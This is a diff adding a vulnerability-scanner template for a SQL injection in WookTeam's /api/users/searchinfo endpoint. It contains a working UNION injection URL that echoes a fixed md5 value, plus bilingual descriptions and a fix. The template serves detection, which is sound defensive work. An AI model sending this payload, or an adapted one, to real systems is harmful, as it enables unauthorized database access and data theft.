@@ -1,0 +1,61 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-cms-wookteam-searchinfo-sqli
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/api/users/searchinfo?where[username]=1%27%29+UNION+ALL+SELECT+NULL%2CCONCAT(0x7e%2C(select+md5(123456))%2C0x7e)%2CNULL%2CNULL%2CNULL%23'
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: where[username] 参数 UNION 注入，带出 select md5(123456) 固定值
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: e10adc3949ba59abbe56e057f20f883e
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: '8.6'
+Fingerprint: WookTeam
+Lang: [java]
+Tags: [sqli]
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: WookTeam searchinfo 接口 SQL 注入（固定值回显验证）
+    Description: |
+      WookTeam 轻量级团队协作系统 /api/users/searchinfo 接口的 where[username] 参数
+      未做参数化处理，可 UNION 注入带出任意查询结果。
+      判定依据（固定值回显）：payload 用 CONCAT(0x7e,(select md5(123456)),0x7e)，
+      只有响应包含固定 md5 值 e10adc3949ba59abbe56e057f20f883e 才判定漏洞——正常查询
+      结果不可能出现该值，误报率极低。
+      已知边界：需要 MySQL；受影响列位次以原验证环境为准，列数不符的版本会漏报。
+    Solution: |
+      对 where 查询参数使用预编译参数化查询；接口加鉴权。
+  en:
+    Name: WookTeam searchinfo SQL Injection (Fixed-value Echo Verify)
+    Description: |
+      The where[username] parameter of the WookTeam /api/users/searchinfo endpoint is not
+      parameterized, allowing UNION injection to exfiltrate arbitrary query results.
+      Detection (fixed-value echo): the payload uses CONCAT(0x7e,(select md5(123456)),0x7e); a hit
+      requires the fixed md5 e10adc3949ba59abbe56e057f20f883e in the response, which normal results
+      never contain.
+      Known limits: requires MySQL; versions with different column counts may not be detected.
+    Solution: |
+      Parameterize the where query arguments; add authentication to the endpoint.
